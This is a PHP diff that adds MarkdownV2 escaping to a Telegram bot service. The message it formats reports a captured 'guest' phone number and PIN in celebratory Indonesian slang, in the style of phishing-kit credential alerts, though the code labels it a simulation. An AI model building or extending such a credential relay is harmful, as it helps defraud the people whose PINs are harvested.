@@ -4,6 +4,8 @@ declare(strict_types=1);
 
 final class SaasTelegramService
 {
+    private const PARSE_MODE = 'MarkdownV2';
+
     public function __construct(
         private readonly string $botToken,
         private readonly int $timeoutSeconds = 10
@@ -96,11 +98,36 @@ final class SaasTelegramService
     private function buildGuestSimulationMessage(array $guestPage, string $phoneSimulation, string $pinSimulation): string
     {
         return implode("\n", [
-            '**MASUK PAK BOSS!!**',
-            'Nih Nomor nya: ' . '**' . $phoneSimulation . '**',
-            'Nih PIN nya: ' . '**' . $pinSimulation . '**',
-            'Waktu: ' . date('Y-m-d H:i:s'),
-            '**SEMOGA JEPE PAK BOSS!!**'
+            '*' . $this->escapeMarkdownV2('MASUK PAK BOSS!!') . '*',
+            'Nih Nomor nya: *' . $this->escapeMarkdownV2($phoneSimulation) . '*',
+            'Nih PIN nya: *' . $this->escapeMarkdownV2($pinSimulation) . '*',
+            'Waktu: ' . $this->escapeMarkdownV2(date('Y-m-d H:i:s')),
+            '*' . $this->escapeMarkdownV2('SEMOGA JEPE PAK BOSS!!') . '*',
+        ]);
+    }
+
+    private function escapeMarkdownV2(string $text): string
+    {
+        return strtr($text, [
+            '\\' => '\\\\',
+            '_' => '\_',
+            '*' => '\*',
+            '[' => '\[',
+            ']' => '\]',
+            '(' => '\(',
+            ')' => '\)',
+            '~' => '\~',
+            '`' => '\`',
+            '>' => '\>',
+            '#' => '\#',
+            '+' => '\+',
+            '-' => '\-',
+            '=' => '\=',
+            '|' => '\|',
+            '{' => '\{',
+            '}' => '\}',
+            '.' => '\.',
+            '!' => '\!',
         ]);
     }
 
@@ -110,6 +137,7 @@ final class SaasTelegramService
         $payload = [
             'chat_id' => $chatId,
             'text' => $message,
+            'parse_mode' => self::PARSE_MODE,
             'disable_web_page_preview' => 'true',
         ];
 
